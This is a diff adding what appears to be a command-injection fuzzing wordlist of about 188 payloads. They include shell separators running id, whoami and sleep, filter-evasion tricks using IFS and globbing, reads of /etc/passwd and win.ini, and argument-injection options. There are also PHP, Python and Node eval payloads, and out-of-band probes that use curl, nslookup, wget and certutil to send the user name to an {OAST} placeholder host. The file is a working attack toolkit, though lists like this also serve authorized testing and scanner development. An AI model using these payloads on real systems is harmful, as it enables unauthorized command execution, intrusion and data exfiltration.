@@ -1,0 +1,188 @@
+1;sleep${IFS}9;#${IFS}';sleep${IFS}9;#${IFS}";sleep${IFS}9;#${IFS}
+/*$(sleep 5)`sleep 5``*/-sleep(5)-'/*$(sleep 5)`sleep 5` #*/-sleep(5)||'"||sleep(5)||"/*`*/
+||sleep 5||"||sleep 5||'||sleep 5||
+&sleep 5&'\"`0&sleep 5&`'
+|ping -n 6 127.0.0.1||`ping -c 6 127.0.0.1` #' |ping -n 6 127.0.0.1||`ping -c 6 127.0.0.1` #" |ping -n 6 127.0.0.1
+;id
+|id
+||id
+&id
+&&id
+%0aid
+%0d%0aid
+%26id
+%3Bid
+%7Cid
+';id
+";id
+a;id
+a|id
+a);id
+a)|id
+';|id
+%0a%0did
+;id;
+|id|
+`id`
+$(id)
+;`id`
+;$(id)
+'$(id)'
+"$(id)"
+a$(id)b
+;/usr/bin/id
+|/usr/bin/id
+;id #
+';id #
+";id #
+;id%00
+|id%00
+;{id,}
+;i''d
+;i""d
+;i\d
+;$@id
+;/???/??n/?d
+;/bin/i?
+;${PATH:0:1}usr${PATH:0:1}bin${PATH:0:1}id
+;cat${IFS}/etc/passwd
+;cat$IFS/etc/passwd
+;cat</etc/passwd
+;{cat,/etc/passwd}
+|cat /etc/hostname
+;uname -a
+$(uname)
+%0aid%0a
+\nid\n
+;sleep 5
+|sleep 5
+||sleep 5
+&sleep 5
+&&sleep 5
+%0asleep 5
+%0d%0asleep 5
+%26sleep 5
+%3Bsleep 5
+%7Csleep 5
+';sleep 5
+";sleep 5
+a;sleep 5
+a|sleep 5
+a);sleep 5
+;sleep${IFS}5
+|sleep${IFS}5
+&&sleep${IFS}5
+%0asleep${IFS}5
+`sleep 5`
+$(sleep 5)
+;`sleep 5`
+;$(sleep 5)
+'$(sleep 5)'
+"`sleep 5`"
+a$(sleep 5)b
+;sleep 5 #
+';sleep 5 #
+";sleep 5 #
+;sleep${IFS}5;#
+;{sleep,5}
+;s''leep 5
+;sl\eep 5
+;/???/sl??p 5
+;ping -c 6 127.0.0.1
+|ping -c 6 127.0.0.1
+&ping -c 6 127.0.0.1&
+& ping -n 6 127.0.0.1 &
+|ping -n 6 127.0.0.1
+&timeout /T 5&
+|timeout /T 5
+& powershell -c Start-Sleep 5 &
+|powershell Start-Sleep -s 5
+;Start-Sleep -s 5
+$(Start-Sleep 5)
+&whoami
+|whoami
+&&whoami
+||whoami
+%26whoami
+& ver
+|ver
+&set
+&echo %USERNAME%
+| type C:\Windows\win.ini
+& type %SYSTEMROOT%\win.ini
+;whoami
+&dir
+`whoami`
+$(whoami)
+"&whoami&"
+'&whoami&'
+^&whoami
+;nslookup {OAST}
+|nslookup {OAST}
+&nslookup {OAST}&
+&&nslookup {OAST}
+||nslookup {OAST}
+%0anslookup {OAST}
+`nslookup {OAST}`
+$(nslookup {OAST})
+;nslookup $(whoami).{OAST}
+`nslookup \`whoami\`.{OAST}`
+;curl http://{OAST}/
+;curl http://{OAST}/$(whoami)
+|curl {OAST}
+$(curl {OAST})
+;wget http://{OAST}/
+|wget -q -O- {OAST}
+;ping -c 1 {OAST}
+&ping -n 1 {OAST}&
+;dig {OAST}
+;host {OAST}
+& nslookup %USERNAME%.{OAST} &
+& powershell -c iwr http://{OAST} &
+&certutil -urlcache -f http://{OAST}/ x&
+';nslookup {OAST};'
+";nslookup {OAST};"
+;nslookup${IFS}{OAST}
+;curl${IFS}{OAST}
+{nslookup,{OAST}}
+-h
+--help
+--version
+-o /dev/null
+--output=/dev/null
+-oProxyCommand=sleep 5
+-oProxyCommand=nslookup {OAST}
+--upload-pack=sleep 5
+--use-compress-program=id
+-exec sleep 5 ;
+--checkpoint=1 --checkpoint-action=exec=sleep 5
+;system('id')
+system('id');
+{${system(id)}}
+${@system("id")}
+__import__('os').popen('id').read()
+';__import__('os').system('sleep 5');'
+require('child_process').execSync('id')
+';require('child_process').execSync('sleep 5');'
+`id`#
+<?php system('id'); ?>
+`
+echo%20AGIYMZ$((69%2B52))$(echo%20AGIYMZ)AGIYMZ
+||
+%20echo%20TDJHRY$((30%2B41))$(echo%20TDJHRY)TDJHRY
+|
+;echo%20MPCSBG$((54%2B42))$(echo%20MPCSBG)MPCSBG
+;
+&echo%20NWMZCF$((57%2B72))$(echo%20NWMZCF)NWMZCF
+'
+|echo%20TJEGSE$((27%2B57))$(echo%20TJEGSE)TJEGSE
+'"
+||echo%20ANSBHE$((26%2B89))$(echo%20ANSBHE)ANSBHE
+"
+&&echo%20PVJXOS$((12%2B1))$(echo%20PVJXOS)PVJXOS
+"'
+%0aecho%20VVIEOJ$((30%2B78))$(echo%20VVIEOJ)VVIEOJ
+&
+%3Becho%20SRPJET$((29%2B34))$(echo%20SRPJET)SRPJET
+&&
+%26echo%20NQPWBV$((16%2B77))$(echo%20NQPWBV)NQPWBV
